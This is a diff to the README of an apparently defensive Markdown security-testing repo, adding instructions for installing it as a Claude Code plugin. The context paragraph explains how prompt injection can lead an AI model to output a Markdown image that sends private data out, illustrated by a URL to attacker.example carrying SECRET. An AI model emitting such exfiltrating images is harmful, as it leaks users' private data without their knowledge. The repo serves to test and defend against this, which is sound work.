@@ -53,7 +53,20 @@ Markdown cases to paste into any app that renders Markdown (chat, comments, note
 
 When an app renders Markdown written by an AI model, prompt injection can make the model write an image whose URL carries private data, such as `![](https://attacker.example/p.png?d=SECRET)`. The browser loads the image and sends the data, with no click and no script. HTML sanitizers like DOMPurify allow these images by default because they aren't XSS. Blocking them needs an image domain allowlist, an image proxy, or a Content-Security-Policy `img-src` rule.
 
-## How to use
+## Claude Code plugin
+
+This repo is also a Claude Code plugin. It runs the same cases through your project's real Markdown pipeline (renderer, plugins and sanitizer), checks the HTML, and reports what fails with the fix for your setup.
+
+```
+/plugin marketplace add stavares843/markdown-testing
+/plugin install markdown-security-test@markdown-testing
+```
+
+Then ask Claude whether your Markdown rendering is safe, or run `/md-test`.
+
+The cases live in `skills/markdown-security-test/cases.json`, which the page loads too.
+
+## How to use the page
 
 1. Open the page.
 2. Copy a case (or use Copy all) and paste it into your app.
